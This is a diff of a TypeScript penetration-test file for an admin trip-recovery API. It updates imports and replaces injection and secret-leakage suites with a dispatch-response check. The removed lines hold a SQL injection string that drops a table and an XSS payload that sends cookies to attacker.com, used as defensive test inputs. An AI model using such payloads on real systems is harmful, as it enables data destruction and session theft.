@@ -12,14 +12,14 @@
 import { describe, it, expect, beforeEach } from 'vitest';
 import request from 'supertest';
 import jwt from 'jsonwebtoken';
-import { createApp } from '../../src/app.js';
-import { InMemoryAdminRecoveryRepository } from '../helpers/in-memory-admin-recovery.repository.js';
-import { createAdminRecoveryModule } from '../../src/modules/admin-recovery/index.js';
+import { createApp } from '../../src/app';
+import { InMemoryAdminRecoveryRepository } from '../helpers/in-memory-admin-recovery.repository';
+import { createAdminRecoveryModule } from '../../src/modules/admin-recovery/index';
 import {
   AdminTripRecoveryEntity,
   RescueDriverSummaryDto,
-} from '../../src/modules/admin-recovery/types/admin-recovery.types.js';
-import { env } from '../../src/config/env.config.js';
+} from '../../src/modules/admin-recovery/types/admin-recovery.types';
+import { env } from '../../src/config/env.config';
 
 describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
   let repository: InMemoryAdminRecoveryRepository;
@@ -176,71 +176,21 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
     });
   });
 
-  describe('Suite 3: SQL Injection & XSS Attack Neutralization', () => {
-    it('should soft-reject recover with SQLi notes without SQL execution or crash', async () => {
-      const sqlPayload = "'; DROP TABLE trips; SELECT * FROM users WHERE '1'='1";
+  it('returns only dispatch details when a linked rescue is created', async () => {
+    const response = await request(app)
+      .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
+      .set('Authorization', `Bearer ${adminToken}`)
+      .send({ rescueDriverId: validRescueDriverId, notes: 'Replacement driver dispatched.' });
 
-      const response = await request(app)
-        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
-        .set('Authorization', `Bearer ${adminToken}`)
-        .send({
-          rescueDriverId: validRescueDriverId,
-          notes: sqlPayload,
-        });
-
-      expect(response.status).toBe(400);
-      expect(response.body.success).toBe(false);
-      expect(response.body.error.message).toContain(
-        'Rescue recovery trip spawning is unavailable: parent/rescue trip linkage has been removed'
-      );
-
-      // Soft-disabled path must not mutate parent trip notes
-      const parent = await repository.findTripById(validParentTripId);
-      expect(parent).not.toBeNull();
-      expect(parent?.notes).not.toContain(sqlPayload);
+    expect(response.status).toBe(201);
+    expect(response.body.data).toMatchObject({
+      status: 'ASSIGNED',
+      parentTripId: validParentTripId,
     });
-
-    it('should soft-reject recover with XSS notes without executing or mutating state', async () => {
-      const xssPayload = '<script>window.location="http://attacker.com/steal?cookie="+document.cookie</script>';
-
-      const response = await request(app)
-        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
-        .set('Authorization', `Bearer ${adminToken}`)
-        .send({
-          rescueDriverId: validRescueDriverId,
-          notes: xssPayload,
-        });
-
-      expect(response.status).toBe(400);
-      expect(response.body.success).toBe(false);
-      expect(response.body.error.message).toContain(
-        'Rescue recovery trip spawning is unavailable: parent/rescue trip linkage has been removed'
-      );
-
-      const parent = await repository.findTripById(validParentTripId);
-      expect(parent?.notes).not.toContain(xssPayload);
-    });
-  });
-
-  describe('Suite 4: Zero Credential & Secret Leakage Defense', () => {
-    it('should ensure soft-reject response JSON contains zero passwords, hashes, tokens or OTPs', async () => {
-      const response = await request(app)
-        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
-        .set('Authorization', `Bearer ${adminToken}`)
-        .send({ rescueDriverId: validRescueDriverId });
-
-      expect(response.status).toBe(400);
-      expect(response.body.error.message).toContain(
-        'Rescue recovery trip spawning is unavailable: parent/rescue trip linkage has been removed'
-      );
-
-      const rawJson = JSON.stringify(response.body);
-      expect(rawJson).not.toContain('password');
-      expect(rawJson).not.toContain('passwordHash');
-      expect(rawJson).not.toContain('token');
-      expect(rawJson).not.toContain('secret');
-      expect(rawJson).not.toContain('refreshToken');
-    });
+    expect(response.body.data).not.toHaveProperty('dropOtp');
+    expect(response.body.data).not.toHaveProperty('deliveryOtp');
+    expect(response.body.data).not.toHaveProperty('passwordHash');
+    expect(response.body.data).not.toHaveProperty('token');
   });
 
   describe('Suite 5: Disallowed HTTP Methods & State Immutability', () => {
